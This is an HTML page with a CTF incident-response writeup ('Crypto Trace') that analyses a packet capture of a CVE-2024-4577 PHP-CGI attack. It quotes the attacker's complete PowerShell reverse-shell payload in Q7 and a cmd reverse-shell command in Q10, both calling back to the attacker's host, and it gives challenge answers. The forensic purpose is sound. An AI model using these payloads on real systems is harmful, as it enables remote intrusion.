@@ -1,0 +1,102 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Crypto Trace | Writeup · Gregorius Ramothy</title>
+<meta name="description" content="Incident Response writeup from RISE THE RANGER 2 2026.">
+<meta name="theme-color" content="#14213d">
+<meta name="color-scheme" content="dark">
+<meta name="robots" content="noindex, nofollow">
+<link rel="icon" href="../favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="../assets/css/style.css">
+<script>document.documentElement.classList.add("js");</script>
+<script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+
+<a class="skip-link" href="#content">Skip to content</a>
+<div class="progress" aria-hidden="true"></div>
+
+<nav class="site-nav" aria-label="Primary">
+  <div class="wrap nav-inner">
+    <button class="menu-btn" id="menu-toggle" aria-label="Menu" aria-expanded="false" aria-controls="nav-links">
+      <span></span><span></span>
+    </button>
+    <div class="links" id="nav-links">
+      <a href="../index.html#experience">Experience</a>
+      <a href="../index.html#achievements">Achievements</a>
+      <a href="../index.html#writeups" aria-current="true">Writeups</a>
+      <a href="../index.html#skills">Skills</a>
+      <a href="../index.html#contact">Contact</a>
+    </div>
+  </div>
+</nav>
+
+<main id="content">
+<article class="wu-page wrap">
+  <p class="wu-back"><a href="../index.html#writeups">← All writeups</a></p>
+  <header class="wu-page-head">
+    <p class="label">RISE THE RANGER 2 · 2026</p>
+    <h1>Crypto Trace</h1>
+    <div class="wu-meta">
+      <span class="wu-cat">Incident Response</span><span class="wu-diff">stage 1</span>
+    </div>
+  </header>
+  <div class="wu-body">
+<p><strong>Q1:</strong> <code>192.168.170.128</code></p>
+<p><img src="assets/rtr-408c3d33de.webp" alt="Screenshot 1 from the Crypto Trace writeup" width="1200" height="618" loading="lazy" decoding="async"></p>
+<p>Looking at the endpoints, the local network has only 2 hosts: <code>192.168.170.130</code> and <code>192.168.170.128</code>. I tried both. The second one was accepted, so <code>192.168.170.130</code> is the victim server.</p>
+<p><strong>Q2:</strong> <code>8</code></p>
+<p>After I knew the attacker and the victim, I filtered the connections from the attacker to the victim.</p>
+<p><img src="assets/rtr-6cda154621.webp" alt="Screenshot 2 from the Crypto Trace writeup" width="1200" height="619" loading="lazy" decoding="async"></p>
+<p>The attacker ran a SYN scan on many ports. To find the open ports, I looked for SYN-ACK replies from the victim.</p>
+<p><img src="assets/rtr-3ca2ae015e.webp" alt="Screenshot 3 from the Crypto Trace writeup" width="1200" height="619" loading="lazy" decoding="async"></p>
+<p>The victim replied on 8 ports: <code>22</code>, <code>443</code>, <code>445</code>, <code>3389</code>, <code>139</code>, <code>80</code>, <code>135</code>, <code>5357</code>.</p>
+<p><strong>Q3:</strong> <code>22</code></p>
+<p>The first open port is port 22, as shown in the Q2 image.</p>
+<p><strong>Q4:</strong> <code>CVE-2024-4577</code></p>
+<p>I saw a suspicious POST scan from the attacker to the victim.</p>
+<p><img src="assets/rtr-3338572909.webp" alt="Screenshot 4 from the Crypto Trace writeup" width="1200" height="619" loading="lazy" decoding="async"></p>
+<p>The pattern <code>%ADd</code>, <code>allow_url_include=1</code>, and <code>auto_prepend_file=php://input</code> points to a PHP-CGI argument injection:</p>
+<p><img src="assets/rtr-4c5aa3e7dc.webp" alt="Screenshot 5 from the Crypto Trace writeup" width="894" height="671" loading="lazy" decoding="async"></p>
+<p><strong>Q5:</strong> <code>PHP 8.1.25</code></p>
+<p>From that POST frame, I followed the HTTP stream and got the version of the vulnerable product.</p>
+<p><img src="assets/rtr-b039ae9089.webp" alt="Screenshot 6 from the Crypto Trace writeup" width="1200" height="638" loading="lazy" decoding="async"></p>
+<p><strong>Q6:</strong> <code>cristo</code></p>
+<p>The response after <code>whoami</code> in the Q5 image shows <code>desktop-htvplb2\cristo</code>.</p>
+<p><strong>Q7:</strong> <code>2025-01-22 16:47:32</code></p>
+<p>In POST packet 6, the attacker sent a reverse shell payload:</p>
+<pre><code class="language-php">&lt;?php system('powershell -NoP -NonI -W Hidden -Exec Bypass -Command &quot;$client = New-Object System.Net.Sockets.TCPClient(\'192.168.170.128\',4545);$stream = $client.GetStream();[byte[]] $buffer = 0..65535|%{0};while(($i = $stream.Read($buffer, 0, $buffer.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($buffer,0,$i);$sendback = (iex $data 2&gt;&amp;1 | Out-String );$sendback2  = $sendback + \'PS \';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()&quot;'); ?&gt;
+</code></pre>
+<p><img src="assets/rtr-736993132c.webp" alt="Screenshot 7 from the Crypto Trace writeup" width="1200" height="619" loading="lazy" decoding="async"></p>
+<p><strong>Q8:</strong> <code>T1190</code></p>
+<p>This is chained from CVE-2024-4577.</p>
+<p><img src="assets/rtr-75381f9396.webp" alt="Screenshot 8 from the Crypto Trace writeup" width="870" height="308" loading="lazy" decoding="async"></p>
+<p><strong>Q9:</strong> <code>GodPotato-NET4.exe</code></p>
+<p><img src="assets/rtr-03715f939e.webp" alt="Screenshot 9 from the Crypto Trace writeup" width="1200" height="619" loading="lazy" decoding="async"></p>
+<p>I followed the TCP stream of the reverse shell, then moved to the next stream. The attacker ran several commands after getting access. One of them installed <code>GodPotato-NET4.exe</code> for privilege escalation.</p>
+<p><strong>Q10:</strong> <code>./TimeProvider.exe -cmd "time.exe 192.168.170.128 5555 -e cmd"</code></p>
+<p>The Q9 image shows the attacker running this command on that malicious file.</p>
+<p><strong>Q11:</strong> <code>Cannot create process Win32Error:2</code></p>
+<p><img src="assets/rtr-464f517674.webp" alt="Screenshot 10 from the Crypto Trace writeup" width="1200" height="619" loading="lazy" decoding="async"></p>
+<p>Running that command failed. The error code is attached.</p>
+  </div>
+  <nav class="wu-pager" aria-label="Writeups">
+    <a class="wu-pager-link wu-prev" href="rtr2-2026-binary-insight.html"><span>← Previous</span>Binary Insight</a>
+    <a class="wu-pager-link wu-next" href="rtr2-2026-network-sentinel.html"><span>Next →</span>Network Sentinel</a>
+  </nav>
+  <p class="wu-source">Source: <a href="https://github.com/rem0vegg/writeups/blob/main/2026/RISETHERANGER2/stage-1/Operation%20Crypto%20Trace.md" target="_blank" rel="noopener noreferrer">view the markdown on GitHub ↗</a></p>
+</article>
+</main>
+
+<footer class="site-footer">
+  <div class="wrap">
+    <span>© <span id="year">2026</span> Gregorius Ramothy Lumban Raja</span>
+    <span>Jakarta, Indonesia</span>
+    <a href="../index.html#top">Top ↑</a>
+  </div>
+</footer>
+
+</body>
+</html>
